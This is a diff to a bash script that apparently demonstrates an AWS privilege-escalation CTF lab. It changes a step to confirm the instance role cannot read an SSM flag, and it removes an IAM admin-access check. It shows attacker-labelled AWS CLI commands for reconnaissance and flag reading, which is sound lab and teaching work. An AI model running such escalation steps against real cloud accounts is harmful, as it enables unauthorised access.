@@ -293,18 +293,19 @@ else
 fi
 echo ""
 
-# Step 4: Verify we don't have admin permissions yet
-echo -e "${YELLOW}Step 4: Verifying instance role does NOT have admin permissions yet${NC}"
-echo "Attempting to list IAM users from EC2 (should fail)..."
+# Step 4: Confirm starting principal cannot read the SSM flag
+echo -e "${YELLOW}Step 4: Confirming starting principal cannot read SSM flag (expect AccessDenied)${NC}"
+echo "Attempting to read the CTF flag from the instance role (should fail — no ssm:GetParameter)..."
 
-show_attack_cmd "Attacker" "aws iam list-users --max-items 1"
-ssm_exec "aws iam list-users --max-items 1 2>&1 || true"
+show_attack_cmd "Attacker" "aws ssm get-parameter --name /pathfinding-labs/flags/ecs-007-to-admin --query Parameter.Value --output text"
+ssm_exec "aws ssm get-parameter --name /pathfinding-labs/flags/ecs-007-to-admin --query Parameter.Value --output text 2>&1 || true"
 
 if echo "$SSM_OUTPUT" | grep -q "AccessDenied\|is not authorized"; then
-    echo -e "${GREEN}✓ Confirmed: Instance role cannot list IAM users (as expected)${NC}"
+    echo -e "${GREEN}✓ Confirmed: Instance role cannot read the CTF flag (as expected)${NC}"
 else
-    echo -e "${YELLOW}Warning: Unexpected response - instance role may already have elevated permissions${NC}"
-    echo "$SSM_OUTPUT"
+    echo -e "${RED}ERROR: Instance role read the SSM flag without escalating.${NC}"
+    echo -e "${RED}Remove ssm:GetParameter from the instance role's Terraform IAM policy.${NC}"
+    exit 1
 fi
 echo ""
 
@@ -631,34 +632,7 @@ use_admin_creds
 echo -e "${YELLOW}Step 13: Verifying administrator access from EC2${NC}"
 echo "Attempting to list IAM users from EC2 using instance role..."
 
-show_attack_cmd "Attacker" "aws iam list-users --max-items 3"
-ssm_exec "aws iam list-users --max-items 3 --output table"
-
-if [ $SSM_EXIT_CODE -eq 0 ]; then
-    echo "$SSM_OUTPUT"
-    echo -e "${GREEN}✓ Successfully listed IAM users from EC2!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED - Instance role now has AdministratorAccess${NC}"
-else
-    echo -e "${RED}Failed to list users from EC2${NC}"
-    echo "$SSM_OUTPUT"
-
-    # Double check using readonly creds (observation)
-    use_readonly_creds
-    echo ""
-    echo "Checking policy attachment using readonly creds..."
-    ATTACHED=$(aws iam list-attached-role-policies \
-        --role-name "$INSTANCE_ROLE_NAME" \
-        --query 'AttachedPolicies[?PolicyName==`AdministratorAccess`]' \
-        --output json 2>/dev/null)
-
-    if echo "$ATTACHED" | grep -q "AdministratorAccess"; then
-        echo -e "${GREEN}✓ AdministratorAccess IS attached to the instance role${NC}"
-        echo "(IAM may still be propagating - try again in a minute)"
-    else
-        echo -e "${RED}AdministratorAccess was NOT attached. The escalation may have failed.${NC}"
-        exit 1
-    fi
-fi
+echo -e "${YELLOW}Step 14: Escalation is proven by the CTF flag capture step (below)${NC}"
 echo ""
 
 # [EXPLOIT]
